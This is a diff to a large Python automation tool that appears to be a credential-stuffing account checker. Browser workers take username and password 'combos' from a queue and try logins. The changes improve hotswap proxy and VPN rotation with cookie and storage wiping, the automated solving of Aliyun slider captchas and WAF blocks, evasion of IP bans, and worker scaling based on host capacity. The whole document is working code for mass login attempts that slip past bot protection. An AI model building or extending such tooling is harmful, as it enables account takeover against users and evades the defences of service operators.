             max_attempts = 2 if is_metered_slot else 4
@@ -7458,13 +7691,36 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             return False
         if rotate_ip:
             worker_epoch += 1
-        await _close_ctx()
+        _hotswap_mode = bool(rotate_ip and _can_hotswap_cdp(force_respawn=force_respawn))
+        if _hotswap_mode:
+            # Close sibling tabs down to p0 and release previous _PROXY_LOAD slot cleanly before rotating upstream.
+            for ti in range(len(pages) - 1, 0, -1):
+                await _cleanup_page(pages[ti], close_page=True)
+                pages[ti] = None
+            if hasattr(ctx, 'pages'):
+                for _ep in list(ctx.pages):
+                    if _ep is not pages[0]:
+                        await _cleanup_page(_ep, close_page=True)
+            slider_cleared = False
+            if held_proxy_srv:
+                _PROXY_LOAD[held_proxy_srv] = max(0, _PROXY_LOAD.get(held_proxy_srv, 0) - 1)
+                if isinstance(held_proxy_srv, tuple):
+                    _PROXY_LOAD[held_proxy_srv[0]] = max(0, _PROXY_LOAD.get(held_proxy_srv[0], 0) - 1)
+                held_proxy_srv = ''
+        else:
+            await _close_ctx()
         if rotate_ip and cur_proxy_info and _is_metered_slot_url(cur_proxy_info):
-            if not await _rotate_metered_slot_now(cur_proxy_info) and not _VPNPOOL_CFG.get('api_lease_dead'):
+            _rot_ok_init = await _rotate_metered_slot_now(cur_proxy_info)
+            if not _rot_ok_init and not _VPNPOOL_CFG.get('api_lease_dead'):
                 await asyncio.sleep(1.0)
-                await _rotate_metered_slot_now(cur_proxy_info)
+                _rot_ok_init = await _rotate_metered_slot_now(cur_proxy_info)
             if _VPNPOOL_CFG.get('api_lease_dead'):
+                if _hotswap_mode:
+                    await _close_ctx()
                 return False
+            if _hotswap_mode and not _rot_ok_init:
+                _hotswap_mode = False
+                await _close_ctx()
 
         if vpn_coord is not None:
             if vpn_coord.ovpn_failed:
@@ -7730,17 +7986,66 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         raise RuntimeError("PROXY_ENABLED=True but context proxy missing — aborting to protect IP")
 
                 t_ctx0 = time.monotonic()
+                _did_hotswap = False
+                if _hotswap_mode and _can_hotswap_cdp():
+                    _hs_ok = True
+                    if PROXY_ENABLED:
+                        _pb_obj, _pb_port, _pb_slot = owned_bridge_ref
+                        _px_conf_hs = ctx_opts['proxy']
+                        if _pb_slot:
+                            if _is_metered_slot_url(_px_conf_hs):
+                                _hs_ok = False
+                            else:
+                                _hs_ok = bool(_pb_obj.update_slot(_pb_slot, _build_raw_proxy_url(_px_conf_hs)))
+                        else:
+                            _su_hs = _px_conf_hs.get('username') or ''
+                            if (not _is_metered_slot_url(_px_conf_hs)) or _pb_obj is not _METER_PROXY or _su_hs not in _pb_obj._slots:
+                                _hs_ok = False
+                    if _hs_ok:
+                        if hasattr(ctx, 'clear_cookies'):
+                            await asyncio.wait_for(ctx.clear_cookies(), timeout=5.0)
+                        with contextlib.suppress(Exception):
+                            await asyncio.wait_for(
+                                pages[0].evaluate("() => { try { localStorage.clear(); } catch(_) {} try { sessionStorage.clear(); } catch(_) {} }"),
+                                timeout=3.0,
+                            )
+                        await _goto_login_and_prep(pages[0])
+                        ctx_vpn_epoch = vpn_coord.epoch if vpn_coord else 0
+                        stats['proxy_ctx'] += 1
+                        _did_hotswap = True
+                    else:
+                        _hotswap_mode = False
+                        _saved_px = cur_proxy_info
+                        _saved_rot = rot_user_info
+                        await _close_ctx()
+                        cur_proxy_info = _saved_px
+                        rot_user_info = _saved_rot
+                        held_proxy_srv = _proxy_key(cur_proxy_info) if cur_proxy_info else ''
+                        if held_proxy_srv:
+                            _PROXY_LOAD[held_proxy_srv] = _PROXY_LOAD.get(held_proxy_srv, 0) + 1
+                            _PROXY_LOAD[held_proxy_srv[0]] = _PROXY_LOAD.get(held_proxy_srv[0], 0) + 1
+                        if browser_state is not None and not ctx_counted:
+                            ctx_counted = True
+                            browser_state['active'] += 1
+                            browser_state['zero_evt'].clear()
+                if _did_hotswap:
+                    _ctx_dt = time.monotonic() - t_ctx0
+                    if _ctx_dt >= 4.0:
+                        _PERF.record_stall('proxy', _ctx_dt)
+                    return True
                 if _use_cdp_def:
                     px_srv_arg = ''
                     if PROXY_ENABLED:
                         px_srv_arg, owned_bridge_ref = await _open_cdp_proxy_bridge(ctx_opts['proxy'])
                     _launch_kw = {'headless': HEADLESS, 'humanize': True, 'proxy_server': px_srv_arg}
                     if worker_cache_dir and 'disk_cache_dir' in inspect.signature(launch_browser_smart).parameters:
-                        await asyncio.to_thread(_seed_worker_cache_dir, worker_cache_dir)
+                        await _run_daemon_blocking(_seed_worker_cache_dir, worker_cache_dir, timeout_s=4.0)
                         _launch_kw['disk_cache_dir'] = worker_cache_dir
                     cdp_b = await launch_browser_smart(**_launch_kw)
                     owned_cdp_b = cdp_b
                     b = cur_browser = cdp_b
+                    if browser_state is not None and browser_state.get('force_recycle'):
+                        browser_state['force_recycle'] = False
                     if not cdp_b.contexts:
                         raise RuntimeError("Chrome CDP default context unavailable")
                     ctx = cdp_b.contexts[0]
@@ -7897,8 +8202,9 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf_blocked')
                 return False
         if not has_pwd:
-            _use_lk, _use_bf = _needs_browser_drag_lock(shared_browser, n_tabs)
-            if not await solve_waf(p0, ctx, drag_lock=(_mlk if _use_lk else None), bring_front=_use_bf):
+            _use_lk, _use_bf = _needs_browser_drag_lock(shared_browser, n_tabs, cdp_per_worker=_use_cdp_def)
+            _eff_dlk = (_get_win_fill_lock() if (_PLAT.get('is_win') and _use_bf) else _mlk) if _use_lk else None
+            if not await solve_waf(p0, ctx, drag_lock=_eff_dlk, bring_front=_use_bf):
                 _last_ctx_err = 'solve_waf_false'
                 return False
             try:
@@ -7914,8 +8220,9 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 const b = document.getElementById('waf_nc_block') || document.getElementById('WAF_NC_WRAPPER');
                 return v(s) || v(b);
             }""")
-            _use_lk2, _use_bf2 = _needs_browser_drag_lock(shared_browser, n_tabs)
-            if has_slider and not await solve_waf(p0, ctx, drag_lock=(_mlk if _use_lk2 else None), bring_front=_use_bf2):
+            _use_lk2, _use_bf2 = _needs_browser_drag_lock(shared_browser, n_tabs, cdp_per_worker=_use_cdp_def)
+            _eff_dlk2 = (_get_win_fill_lock() if (_PLAT.get('is_win') and _use_bf2) else _mlk) if _use_lk2 else None
+            if has_slider and not await solve_waf(p0, ctx, drag_lock=_eff_dlk2, bring_front=_use_bf2):
                 _last_ctx_err = 'recheck_slider_false'
                 return False
         except Exception as _sl_e:
@@ -7972,7 +8279,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     raise
             if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                 return False
-            await _close_ctx()
+            if (not _can_hotswap_cdp()) or t >= (tries - 1):
+                await _close_ctx()
             await asyncio.sleep(0.5 * (t + 1))
         return False
 
@@ -8185,9 +8493,14 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             raise RuntimeError("OpenVPN rotation failed - stopping worker to protect IP")
                         if _VPNPOOL_CFG.get('api_lease_dead'):
                             raise RuntimeError("ufasproxy lease expired/closed - stopping worker")
-                        _use_lk_t, _use_bf_t = _needs_browser_drag_lock(shared_browser, n_tabs)
-                        _mlk = _get_browser_mouse_lock(cur_browser) if _use_lk_t else None
-                        _wflk = (_mlk if _use_lk_t else contextlib.nullcontext()) if _use_cdp_def else (_get_win_fill_lock() if _PLAT.get('is_win') else _mlk)
+                        _use_lk_t, _use_bf_t = _needs_browser_drag_lock(shared_browser, n_tabs, cdp_per_worker=_use_cdp_def)
+                        if _use_lk_t and _PLAT.get('is_win') and _use_bf_t:
+                            _win_fg_lk = _get_win_fill_lock()
+                            _mlk = _win_fg_lk
+                            _wflk = _win_fg_lk
+                        else:
+                            _mlk = _get_browser_mouse_lock(cur_browser) if _use_lk_t else None
+                            _wflk = (_mlk if _use_lk_t else contextlib.nullcontext()) if _use_cdp_def else (_get_win_fill_lock() if _PLAT.get('is_win') else _mlk)
                         kind, res_data = await do_login_via_browser(
                             p_tab, ctx, u, pw, wid, waf_lock=(waf_lock if _use_lk_t else None),
                             drag_lock=_mlk, bring_front=_use_bf_t, fill_lock=_wflk,
@@ -8457,11 +8770,12 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                     _PROXY_WAF_STREAK[pk] = 0
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf')
                             elif _is_post_405:
-                                _repeat_405 = (ctx_waf_hits >= 2 or _acct_retries[retry_key] >= 2 or _PROXY_WAF_STREAK[pk] >= 2)
-                                _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + (3 if _repeat_405 else 1)
-                                if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
-                                    _PROXY_WAF_STREAK[pk] = 0
-                                    _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf')
+                                _repeat_405 = (ctx_waf_hits >= 2 or _acct_retries[retry_key] >= 2)
+                                if _repeat_405:
+                                    _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 3
+                                    if _PROXY_FAILS[pk] >= 3 and not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
+                                        _PROXY_WAF_STREAK[pk] = 0
+                                        _maybe_rotate_vpnpool_slot(cur_proxy_info, reason='waf')
                             elif ctx_waf_hits >= 2 or _acct_retries[retry_key] >= 2 or _PROXY_WAF_STREAK[pk] >= 3:
                                 _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 1
                                 if (_PROXY_FAILS[pk] >= 3 or _PROXY_WAF_STREAK[pk] >= 4) and not _is_metered_slot_url(cur_proxy_info) and _usable_gw_slot_count(pool) > 1:
@@ -8765,10 +9079,11 @@ def _read_linux_cpu_ticks() -> tuple[int, int] | None:
         pass
     return None
 
-def _calc_auto_safe_cap(cpus: float, avail_mb: float, t1_js_ms: float, steal_pct: float = 0.0, no_swap: bool = False) -> int:
+def _calc_auto_safe_cap(cpus: float, avail_mb: float, t1_js_ms: float, steal_pct: float = 0.0, no_swap: bool = False, per_ctx_mb: float = 0.0) -> int:
     """Compute safe worker limit based on real V8+DOM speed (ms), CPU steal, and swapless RAM."""
-    res_mb, per_ctx_mb = (600.0, 185.0) if no_swap else (450.0, 160.0)
-    ram_cap = max(1, int(max(0.0, avail_mb - res_mb) / per_ctx_mb)) if avail_mb > 0 else 8
+    res_mb, def_ctx_mb = (600.0, 185.0) if no_swap else (450.0, 160.0)
+    eff_ctx_mb = float(per_ctx_mb) if per_ctx_mb > 0 else def_ctx_mb
+    ram_cap = max(1, int(max(0.0, avail_mb - res_mb) / eff_ctx_mb)) if avail_mb > 0 else 8
     if steal_pct >= 10.0 or t1_js_ms >= 250.0:
         mult = 1.0   # slow DO / Xeon or oversubscribed host
     elif steal_pct >= 4.0 or t1_js_ms >= 175.0:
@@ -8780,12 +9095,13 @@ def _calc_auto_safe_cap(cpus: float, avail_mb: float, t1_js_ms: float, steal_pct
         cap = min(cap, 6)
     return max(1, min(24, ram_cap, cap))
 
-async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_tab: bool = True) -> tuple[int, bool, int, str]:
+async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_tab: bool = True, cdp_per_worker: bool = False) -> tuple[int, bool, int, str]:
     """Real Chromium benchmark (pure V8+DOM compute without sleep) + Linux steal + anti-OOM DO."""
     hw = hw or _detect_vps_hw()
     cpus = max(0.5, float(hw['cpus']))
     avail_mb = float(hw['avail_mb'])
     no_swap = bool(hw.get('no_swap', False))
+    _per_ctx_mb = 280.0 if cdp_per_worker else 0.0
     if browser is None:
         fallback_n = min(4, max(1, int(hw['hw_max'])))
         return fallback_n, False, fallback_n, f"CPU/RAM estimate: {cpus} vCPU · {avail_mb/1024:.1f} GB RAM -> {fallback_n}w"
@@ -8832,7 +9148,7 @@ async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_ta
     except Exception:
         pass
 
-    safe_cap = _calc_auto_safe_cap(cpus, avail_mb, t1_js, steal_pct=0.0, no_swap=no_swap)
+    safe_cap = _calc_auto_safe_cap(cpus, avail_mb, t1_js, steal_pct=0.0, no_swap=no_swap, per_ctx_mb=_per_ctx_mb)
     levels = sorted({v for v in (2, 4, 6, 8, 10, 12, 16, 20, safe_cap) if 2 <= v <= safe_cap})
     if not levels:
         levels = [1]
@@ -8850,7 +9166,7 @@ async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_ta
         st1 = _read_linux_cpu_ticks()
         if st0 and st1 and st1[0] > st0[0]:
             last_steal = max(0.0, (st1[1] - st0[1]) * 100.0 / (st1[0] - st0[0]))
-            safe_cap = min(safe_cap, _calc_auto_safe_cap(cpus, avail_mb, t1_js, steal_pct=last_steal, no_swap=no_swap))
+            safe_cap = min(safe_cap, _calc_auto_safe_cap(cpus, avail_mb, t1_js, steal_pct=last_steal, no_swap=no_swap, per_ctx_mb=_per_ctx_mb))
             if n > safe_cap:
                 break
         ok_res = [r for r in res if not isinstance(r, BaseException)]
@@ -8873,12 +9189,13 @@ async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_ta
 
     slow_host = t1_js >= 240.0 or last_steal >= 8.0 or no_swap
     headroom_max = min(safe_cap, best_n + (1 if (safe_cap > best_n and slow_host) else (2 if safe_cap > best_n else 0)))
-    # Linux SwiftShader (V8>=95ms) janks Aliyun slider frames when >=2 Chromium+Xvfb processes contend on CPU
+    # Linux SwiftShader (V8>=95ms) janks Aliyun slider frames & click stability when >=2 Chromium+Xvfb processes contend on CPU
     if not _PLAT['is_win'] and t1_js >= 95.0:
         best_n = min(best_n, 1)
         headroom_max = min(headroom_max, 1)
-    # Multi-tab (2-tab) overlaps ~90% network wait whenever CPU/RAM has headroom (safe via per-browser drag lock)
-    two_t = bool(choose_two_tab and t1_js <= 200.0 and last_steal < 6.0 and avail_mb >= 1400)
+    # Multi-tab (2-tab): for cdp_per_worker prefer 1 tab/Chrome when >=2 isolated contexts are viable (eliminates LOCK 10%, bring_front, 2x WAF/IP)
+    _can_two_t = bool(choose_two_tab and t1_js <= 200.0 and last_steal < 6.0 and avail_mb >= 1400)
+    two_t = False if (cdp_per_worker and best_n >= 2) else _can_two_t
     steal_str = f" steal:{last_steal:.0f}%" if last_steal >= 1.0 else ""
     tier = "slow/oversub" if (t1_js >= 250.0 or last_steal >= 10.0) else ("medium" if t1_js >= 175.0 else "fast")
     swap_str = " no-swap" if no_swap else ""
@@ -9444,7 +9761,7 @@ async def async_main():
         default_w = 2 if _PLAT['is_android'] else 4
         if auto_workers:
             workers = hw_info['hw_max']
-            auto_two_tab = (args.two_tab is None)
+            auto_two_tab = (args.two_tab is None) and not int(getattr(args, 'tabs', 0) or 0)
         else:
             workers = max(1, min(30, _w_arg or default_w))
         HEADLESS = args.headless if args.headless is not None else True
@@ -9920,7 +10237,8 @@ async def async_main():
         start_w = spawn_w
         if auto_workers:
             p_out(f"{c(CYAN)}[*] Benchmarking VPS CPU speed & RAM capacity (auto worker)...{W}")
-            _bw, _b2t, _bhmax, _bmsg = await _benchmark_vps_capacity(browser_slots[0]['browser'], hw=hw_info, choose_two_tab=auto_two_tab)
+            _is_cdp_pw = _is_cdp_non_incognito_browser(browser_slots[0]['browser']) or _will_use_cdp_chrome()
+            _bw, _b2t, _bhmax, _bmsg = await _benchmark_vps_capacity(browser_slots[0]['browser'], hw=hw_info, choose_two_tab=auto_two_tab, cdp_per_worker=_is_cdp_pw)
             start_w = min(_bw, max(1, len(queue)))
             spawn_w = min(max(1, len(queue)), max(start_w, _bhmax))
             NUM_CONTEXTS = workers = spawn_w
@@ -10229,6 +10547,8 @@ async def async_main():
             # Startup probe browser was launched unproxied; release it cleanly so each worker launches proxy-bound non-incognito Chrome.
             await _close_cdp_browser(browser_slots[0]['browser'])
             browser_slots[0]['browser'] = None
+        if cdp_per_worker and spawn_w > 1 and len(queue) >= 10 and not _is_http_cache_seed_fresh():
+            await _prewarm_http_cache_seed(proxy_assignments[0] if PROXY_ENABLED else None)
         _PROXY_FAILS.clear()
         _PROXY_WAF_STREAK.clear()
         stats['total'] = len(queue)
@@ -10637,8 +10957,8 @@ async def async_main():
             _TUI_ACTIVE = False
             sys.stdout.write("\033[?1049l\033[?25h\n")
             sys.stdout.flush()
-        _br_close_to = 2.0 if interrupted else 5.0
-        _pw_stop_to = 1.5 if interrupted else 3.0
+        _br_close_to = 1.5 if interrupted else 3.0
+        _pw_stop_to = 1.2 if interrupted else 2.0
         _desc_pids = set()
         if os.name != 'nt':
             for _dp0 in (list(_driver_pids) + ([_driver_pid] if _driver_pid else [])):
@@ -10649,9 +10969,9 @@ async def async_main():
                 await asyncio.wait_for(asyncio.gather(*(b.close() for b in _open_browsers), return_exceptions=True), timeout=_br_close_to)
             except BaseException:
                 _kill_driver_tree()
-        for _pwi in list(_pw_instances):
+        if _pw_instances:
             try:
-                await asyncio.wait_for(_pwi.stop(), timeout=_pw_stop_to)
+                await asyncio.wait_for(asyncio.gather(*(_pwi.stop() for _pwi in list(_pw_instances)), return_exceptions=True), timeout=_pw_stop_to)
             except BaseException:
                 _kill_driver_tree()
         _pw_instances.clear()
@@ -10662,7 +10982,8 @@ async def async_main():
                     os.kill(_dp, signal.SIGKILL)
                 except Exception:
                     pass
-        _kill_driver_tree()
+        with contextlib.suppress(BaseException):
+            await _run_daemon_blocking(_kill_driver_tree, timeout_s=2.0)
         _driver_pid = None
         if _lookup_exec is not None:
             try:
